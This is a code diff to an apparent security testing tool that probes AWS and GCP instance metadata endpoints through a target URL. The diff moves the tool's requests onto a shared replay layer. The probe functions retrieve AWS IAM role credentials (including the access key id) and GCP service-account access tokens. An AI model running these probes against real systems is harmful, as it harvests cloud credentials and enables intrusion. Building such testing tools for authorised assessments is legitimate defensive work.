@@ -28,6 +28,14 @@ import _contract  # noqa: E402
 # Count the traffic this tool sends: the envelope carries requests_sent.
 _contract.count_requests()
 
+# Each provider's path walk is the shared loop in engine/replay.py: the prepared
+# GETs go through the layer's runner in the order they are listed.
+BASE_DIR = _contract_os.path.dirname(_contract_os.path.dirname(
+    _contract_os.path.dirname(_contract_os.path.abspath(__file__))))
+if BASE_DIR not in _contract_sys.path:
+    _contract_sys.path.insert(0, BASE_DIR)
+from engine import replay  # noqa: E402
+
 
 
 def _session_headers():
@@ -67,6 +75,45 @@ def rate_limited_request(method, url, **kwargs):
         return None
 
 
+def _fetch(req):
+    """This tool's transport, in the shape the replay layer returns.
+
+    The request carries the run's session headers, which is what this tool has
+    always sent, so the layer is given this instead of its own plain send.
+    """
+    try:
+        response = requests.request(req.get("method") or "GET", req.get("url") or "",
+                                    timeout=TIMEOUT,
+                                    headers=dict(req.get("headers") or {}) or None)
+    except requests.RequestException as exc:
+        return {"status": None, "length": 0, "body": "", "headers": {},
+                "content_type": "", "location": "", "elapsed_ms": 0,
+                "error": "%s: %s" % (type(exc).__name__, exc)}
+    headers = {str(k).lower(): str(v) for k, v in (response.headers or {}).items()}
+    return {
+        "status": response.status_code,
+        "length": len(response.content or b""),
+        "body": response.text or "",
+        "headers": headers,
+        "content_type": (headers.get("content-type") or "").split(";")[0].strip().lower(),
+        "location": headers.get("location") or "",
+        "elapsed_ms": 0,
+        "error": "",
+    }
+
+
+def _walk(prepared):
+    """Send prepared GETs in order and return the answers by label."""
+    run = replay.run_requests(prepared, max_requests=len(prepared), delay=RATE_LIMIT,
+                              timeout=TIMEOUT, fetcher=_fetch)
+    return {attempt.get("label"): attempt["response"] for attempt in run["attempts"]}
+
+
+def _answered(answer):
+    """Whether the request completed with HTTP 200, as the caller asks it."""
+    return bool(answer) and not answer.get("error") and answer.get("status") == 200
+
+
 def test_aws(target):
     base = urljoin(target, "/latest/meta-data/")
     endpoints = {
@@ -76,19 +123,23 @@ def test_aws(target):
     }
     data = {}
     findings = []
+    answers = _walk([dict(replay.request("GET", urljoin(base, path),
+                                         headers=_session_headers()), label=name)
+                     for name, path in endpoints.items()])
     for name, path in endpoints.items():
-        url = urljoin(base, path)
-        resp = rate_limited_request("GET", url)
-        if resp and resp.status_code == 200:
+        answer = answers.get(name) or {}
+        if _answered(answer):
             if name == "iam-role":
-                role = resp.text.strip()
+                role = (answer.get("body") or "").strip()
                 if role:
                     findings.append(f"AWS IAM role discovered: {role}")
                     cred_url = urljoin(base, f"iam/security-credentials/{role}")
-                    cred_resp = rate_limited_request("GET", cred_url)
-                    if cred_resp and cred_resp.status_code == 200:
+                    cred_resp = _walk([dict(replay.request("GET", cred_url,
+                                                           headers=_session_headers()),
+                                            label="credentials")]).get("credentials") or {}
+                    if _answered(cred_resp):
                         try:
-                            creds = cred_resp.json()
+                            creds = json.loads(cred_resp.get("body") or "")
                             data["aws"] = {
                                 "role": role,
                                 "access_key_id": creds.get("AccessKeyId"),
@@ -102,7 +153,7 @@ def test_aws(target):
                 else:
                     findings.append("AWS IAM role endpoint reachable but empty")
             else:
-                data.setdefault("aws", {})[name] = resp.text.strip()
+                data.setdefault("aws", {})[name] = (answer.get("body") or "").strip()
                 findings.append(f"AWS {name} discovered")
         else:
             continue
@@ -119,13 +170,16 @@ def test_gcp(target):
     }
     data = {}
     findings = []
+    answers = _walk([dict(replay.request("GET", urljoin(base, path),
+                                         headers={**_session_headers(), **headers}),
+                          label=name)
+                     for name, path in endpoints.items()])
     for name, path in endpoints.items():
-        url = urljoin(base, path)
-        resp = rate_limited_request("GET", url, headers=headers)
-        if resp and resp.status_code == 200:
+        answer = answers.get(name) or {}
+        if _answered(answer):
             if name == "service-account":
                 try:
-                    token_info = resp.json()
+                    token_info = json.loads(answer.get("body") or "")
                     data["gcp"] = {
                         "access_token": token_info.get("access_token"),
                         "expires_in": token_info.get("expires_in"),
@@ -135,7 +189,7 @@ def test_gcp(target):
                 except ValueError:
                     findings.append("GCP token endpoint returned non-JSON")
             else:
-                data.setdefault("gcp", {})[name] = resp.text.strip()
+                data.setdefault("gcp", {})[name] = (answer.get("body") or "").strip()
                 findings.append(f"GCP {name} discovered")
         else:
             continue
